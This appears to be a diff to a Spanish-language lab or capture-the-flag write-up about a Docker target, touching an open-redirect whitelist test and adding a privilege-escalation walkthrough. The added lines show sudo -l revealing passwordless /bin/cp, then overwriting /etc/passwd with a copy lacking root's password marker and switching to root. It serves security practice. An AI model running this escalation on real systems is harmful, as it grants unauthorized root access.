@@ -75,7 +75,7 @@ Al modificar la URL para redirigir a un dominio distinto, por ejemplo:
 http://172.17.0.2/laboratorio2/redirect.php?url=https://duckduckgo.com
 ```
 nos devuelve el mensaje:
->[!NOTA]: Redirección no permitida. Solo puedes redirigirte a Google.
+> [NOTA]: Redirección no permitida. Solo puedes redirigirte a Google.
 
 Esto evidencia que existe una whitelist que intenta limitar la redirección únicamente al dominio google.com.
 
@@ -145,6 +145,7 @@ balu@183ed41231d1:/$ pwd
 balu@183ed41231d1:/$
 ```
 ahora toca cambiar de usario
+ ese secret nos muestra el usuario y la contraseña
 
 ```bash
 su balulito
@@ -162,4 +163,33 @@ balulito@183ed41231d1:/$ whoami
 balulito
 ```
 
-balulerochingon
+ahora hay que ver que permisos tenemos  sudo -l
+```bash
+balulito@283ec4ed79ea:/$ whoami
+balulito
+balulito@283ec4ed79ea:/$ sudo -l
+Matching Defaults entries for balulito on 283ec4ed79ea:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin, use_pty
+
+User balulito may run the following commands on 283ec4ed79ea:
+    (ALL) NOPASSWD: /bin/cp
+balulito@283ec4ed79ea:/$ ls
+```
+
+Ahora vamos copiar ese archivo como /etc/passwd, para que así no nos pida contraseña al intentar iniciar sesión
+como usuario root ya que quitamos la x la cual representa la contraseña.
+
+```bash
+sudo /bin/cp nombrearchivo /etc/passwd
+```
+
+```bash
+
+balulito@283ec4ed79ea:/tmp$ sudo /bin/cp passwd /etc/passwd
+balulito@283ec4ed79ea:/tmp$ ls
+passwd
+balulito@283ec4ed79ea:/tmp$ su
+root@283ec4ed79ea:/tmp# whoami
+```
+
+ya somos root
